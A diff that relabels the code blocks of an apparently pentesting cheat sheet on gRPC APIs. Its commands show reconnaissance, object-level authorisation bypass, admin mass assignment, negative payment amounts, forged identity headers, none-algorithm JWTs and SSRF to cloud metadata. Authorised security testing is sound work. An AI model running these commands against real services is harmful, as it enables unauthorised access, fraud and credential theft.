@@ -40,31 +40,31 @@ gRPC exposes typed remote procedures, commonly transported over HTTP/2. Security
 <summary>Server Reflection &amp; Discovery</summary>
 
 {% code title="Reflection is the #1 recon win — if enabled, you get the full API surface without a .proto file." overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext target:50051 list
 ```
 {% endcode %}
 
 {% code title="Reveals method names like GetAccount, UpdateAccount, DeleteUser" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext target:50051 list package.v1.AccountService
 ```
 {% endcode %}
 
 {% code title="describe works on services, methods, and message types" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext target:50051 describe package.v1.AccountService.GetAccount
 ```
 {% endcode %}
 
 {% code title="Leading dot = fully-qualified type name" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext target:50051 describe .package.v1.GetAccountRequest
 ```
 {% endcode %}
 
 {% code title="Opens a local browser UI; great for non-CLI exploration" overflow="wrap" %}
-```text
+```bash
 grpcui -plaintext target:50051
 ```
 {% endcode %}
@@ -88,7 +88,7 @@ buf curl --schema . --reflect=false http://target:50051/package.v1.AccountServic
 <summary>Reflection Disabled — Working Blind</summary>
 
 {% code title="Recover .proto files from the mobile/web client, source repo, or CI artifacts first." overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -proto api.proto target:50051 describe
 ```
 {% endcode %}
@@ -106,7 +106,7 @@ Search client JS/APK/IPA for *.proto, FileDescriptorProto, or grpc.web service s
 {% endcode %}
 
 {% code title="grpc-web uses POST /pkg.v1.Service/Method with application/grpc-web+proto" overflow="wrap" %}
-```text
+```bash
 grep -aoE '[a-zA-Z0-9_.]+Service' app.bundle.js | sort -u
 ```
 {% endcode %}
@@ -130,43 +130,43 @@ Reconstruct messages from protoc --decode_raw output by assigning field tags to 
 <summary>Invoking &amp; Tampering Messages</summary>
 
 {% code title="The core tampering primitive — change any field value and resend" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{"id": 1337}' target:50051 package.v1.AccountService.GetAccount
 ```
 {% endcode %}
 
 {% code title="@ tells grpcurl to read JSON from stdin" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d @ target:50051 pkg.v1.Svc.Method <<'EOF'\n{"user_id": "victim-uuid"}\nEOF
 ```
 {% endcode %}
 
 {% code title="gRPC has no built-in object-level auth; BOLA is extremely common" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{"user_id": "OTHER_USER"}' target:50051 pkg.v1.AccountService.GetAccount
 ```
 {% endcode %}
 
 {% code title="Servers that map the whole message to an ORM entity are vulnerable" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{"role": "ADMIN", "is_admin": true}' target:50051 pkg.v1.UserService.UpdateProfile
 ```
 {% endcode %}
 
 {% code title="sint/int wire types allow negatives; check refunds, transfers, quantities" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{"amount": -1000}' target:50051 pkg.v1.PaymentService.Transfer
 ```
 {% endcode %}
 
 {% code title="Repeated fields are the gRPC analogue of GraphQL batching attacks" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{"items": [{"id":1},{"id":1}, ... ]}' target:50051 pkg.v1.Cart.Bulk
 ```
 {% endcode %}
 
 {% code title="Default 4MB receive limit is often unset on the server" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -d '{}' -max-msg-sz 209715200 target:50051 pkg.v1.Svc.Method
 ```
 {% endcode %}
@@ -178,43 +178,43 @@ grpcurl -plaintext -d '{}' -max-msg-sz 209715200 target:50051 pkg.v1.Svc.Method
 <summary>Authentication &amp; Metadata</summary>
 
 {% code title="Metadata keys are lowercased; binary values use a -bin suffix" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext -H 'authorization: Bearer eyJ...' target:50051 pkg.v1.Svc.Method
 ```
 {% endcode %}
 
 {% code title="Auth enforced on some interceptors but not others = BFLA" overflow="wrap" %}
-```text
+```bash
 grpcurl -plaintext target:50051 pkg.v1.AdminService.DeleteUser
 ```
 {% endcode %}
 
 {% code title="gRPC just passes the token to your own validation code; flaws are app-side" overflow="wrap" %}
-```text
+```bash
 grpcurl -H 'authorization: Bearer <none-alg-jwt>' ... pkg.v1.Svc.Method
 ```
 {% endcode %}
 
 {% code title="Common when an Envoy/gRPC gateway forwards identity in custom metadata" overflow="wrap" %}
-```text
+```bash
 grpcurl -H 'x-user-id: 1' -H 'x-is-admin: true' ... pkg.v1.Svc.Method
 ```
 {% endcode %}
 
 {% code title="Use -bin for tokens that are raw protobuf/binary, not strings" overflow="wrap" %}
-```text
+```bash
 grpcurl -H 'cookie: session=...' ... ; or -H 'authorization-bin: <base64>'
 ```
 {% endcode %}
 
 {% code title="If -insecure works without a client cert, mTLS is not enforced" overflow="wrap" %}
-```text
+```bash
 grpcurl -insecure -d '...' target:443 pkg.v1.Svc.Method
 ```
 {% endcode %}
 
 {% code title="mTLS authenticates the channel, not the user — authZ can still be broken" overflow="wrap" %}
-```text
+```bash
 grpcurl -cacert ca.pem -cert client.pem -key client.key target:443 list
 ```
 {% endcode %}
@@ -238,7 +238,7 @@ fuzz '{"name": "§FUZZ§"}' against pkg.v1.Svc.Method with an injection wordlist
 {% endcode %}
 
 {% code title="Cloud metadata, internal gRPC services, and 0.0.0.0 bypasses all apply" overflow="wrap" %}
-```text
+```bash
 grpcurl -d '{"url":"http://169.254.169.254/latest/meta-data/"}' ... pkg.v1.Fetch.Get
 ```
 {% endcode %}
@@ -274,7 +274,7 @@ Map status codes: 3 INVALID_ARGUMENT, 5 NOT_FOUND, 7 PERMISSION_DENIED, 12 UNIMP
 <summary>Intercepting &amp; Proxying</summary>
 
 {% code title="gRPC = HTTP/2 + length-prefixed protobuf frames" overflow="wrap" %}
-```text
+```bash
 mitmproxy --mode reverse:http://target:50051 --set http2=true
 ```
 {% endcode %}
